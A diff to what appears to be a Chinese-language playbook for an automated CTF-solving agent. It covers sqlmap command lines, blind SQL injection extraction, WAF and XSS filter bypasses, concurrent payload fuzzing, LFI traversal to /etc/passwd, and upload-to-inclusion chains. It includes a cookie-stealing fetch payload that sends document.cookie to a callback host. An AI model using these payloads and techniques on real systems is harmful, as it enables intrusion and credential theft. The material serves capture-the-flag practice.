@@ -8,6 +8,9 @@
 ## sqlmap 非交互快检约束（sqlmap batch constraints）
 注入快检必须 `--batch` 且严格限速：`sqlmap -u "http://TARGET/item?id=1" --batch --threads=3 --level=2 --risk=1 --timeout=8 --retries=1 --time-sec=2 --flush-session --technique=BEU`。铁律：严禁省略 `--batch`（交互式会挂死）；`--threads ≤ 5`；禁止无目标的全库 dump（超 120s 被进程组强杀）；拿到库名/表名后定向 `--tables` / `--dump -T users --stop=10`。盲注优先自写 `python_exec` 二分脚本（`save_name` 复用），比 sqlmap 更省轮次。
 
+## batch_probe 批量探测原语（batch_probe fuzz_payloads race_burst）
+多载荷差异探测首选 `batch_probe(action="fuzz_payloads", url="...", payloads=[20~30 个变体], session_name="已登录罐")`：支持 `{FUZZ}` 占位与 `param_name`+`param_in`（query/form/json/header/path）注入位，一次并发测完并按「状态码/长度/location/特征」自动聚类（≤8 种长度时精确聚类，否则 100 字节分桶），回显含 Flag 会直接报 `[FLAG_HIT]`；完整明细落 `[full_log_path]` 可 `code_inspect read_lines` 精读。竞态并发首选 `batch_probe(action="race_burst", url="...", burst=20, session_name=...)`：同步屏障齐射 ≤30 请求，输出状态分布与差异组（G1..G6），异常长度组即竞态命中点。两者均自动复用 `http_client` 同名 `session_name` Cookie——黑板 `auth_sessions` 已有罐时直接传，不重复登录。
+
 ## SQLi 盲注二分提取（SQLi blind binary search）
 判 oracle 类型（报错/布尔/延时）后，`python_exec` 用 httpx AsyncClient 按 ASCII 32-126 折半逐字符提取（每字符约 7 请求），脚本 `save_name` 存入 custom_scripts_dir 跨题复用；禁止逐轮手猜。Allowlist/WAF 绕过按序轮换：URL 编码 → 双重 URL 编码 → `/**/` 注释插值 → 大小写混写 → 等价函数（`MID/SUBSTR/LEFT`）→ HPP 参数污染（`?id=1&id=1'`）→ chunked 分块。
 
@@ -27,7 +30,7 @@ SSTI 探测载荷：`{{7*7}}` / `${7*7}` / `<%=7*7%>` / `#{7*7}` 定引擎（Jin
 `PARTIAL FLAG ACCEPTED` 表示还有 Flag：子域、其他角色、管理面板、API 各自藏分；回黑板目标清单挑下一个未测节点；每发现用工具实证后才 `submit_flag`。
 
 ## 服务端 XSS 与校验 Bot 迭代绕过（XSS filter bypass bot iteration）
-先判定场景再选武器：目标自带校验 Bot 且提交后直接回显「过滤提示/报错/Flag」→ 用 `http_client`/`python_exec` 逐轮观察服务端拦截提示与标签剥离规则，系统迭代绕过——标签换型（`<script>`→`<img>`→`<svg>`→`<details open>`→`<math>`），事件属性换型（`onerror`→`onload`→`onanimationstart`→`ontoggle`），变形（大小写混排、双重 URL 编码、`<svg><script>` 嵌套、换行/制表符拆分 `<scr\tipt>`、编码字符集混淆），每次只改一个变量并对比回显差异；**不要盲目干等 `callback_listener`**。只有当场景是「外部 Admin Bot 访问你的链接」或「DOM XSS 需真实浏览器确认」时，才用 `callback_listener start` → 注入 `fetch('http://<回调>/c?d='+encodeURIComponent(document.cookie))` → `poll` 收 Cookie，DOM 场景配 `browser_inspect navigate` + `js_expr`（`document.cookie`）确认真实渲染与过滤结果。
+先判定场景再选武器：目标自带校验 Bot 且提交后直接回显「过滤提示/报错/Flag」→ 用 `batch_probe fuzz_payloads` 一次并发提交 20+ 标签与事件变体，按聚类结果定位存活上下文，再用 `http_client`/`python_exec` 逐轮精调——标签换型（`<script>`→`<img>`→`<svg>`→`<details open>`→`<math>`），事件属性换型（`onerror`→`onload`→`onanimationstart`→`ontoggle`），变形（大小写混排、双重 URL 编码、`<svg><script>` 嵌套、换行/制表符拆分 `<scr\tipt>`、编码字符集混淆），每次只改一个变量并对比回显差异；**不要盲目干等 `callback_listener`**。只有当场景是「外部 Admin Bot 访问你的链接」或「DOM XSS 需真实浏览器确认」时，才用 `callback_listener start` → 注入 `fetch('http://<回调>/c?d='+encodeURIComponent(document.cookie))` → `poll` 收 Cookie，DOM 场景配 `browser_inspect navigate` + `js_expr`（`document.cookie`）确认真实渲染与过滤结果。
 
 ## 文件包含 LFI 与上传伪协议联动（LFI upload chain pseudo-protocol）
 相对深度探测：`../../../../etc/passwd` 逐级增减 `../` 层级观察报错变化；绝对路径被拒时改用相对穿越探针（`..//..//` 双重斜杠、`....//`）与常见 Web 路径锚点（`/var/www/html`、`/app`、`/proc/self/environ`、日志路径）确认读写边界。上传绕过按层推进：后缀白名单（双后缀 `.php.jpg`、`.pht`/`.phtml`、大小写、空格/点结尾）→ MIME 校验（改 `Content-Type`）→ 内容/魔数校验（PNG 头 + PHP 代码、`GIF89a` 前缀）。LFI 升级链：日志投毒（污染 User-Agent 后包含日志文件）→ `/proc/self/environ` → `php://filter/convert.base64-encode/resource=` 读源码 → `phar://` 反序列化；上传与包含联动时先确认上传文件的落盘路径与包含点的相对关系再组装利用。
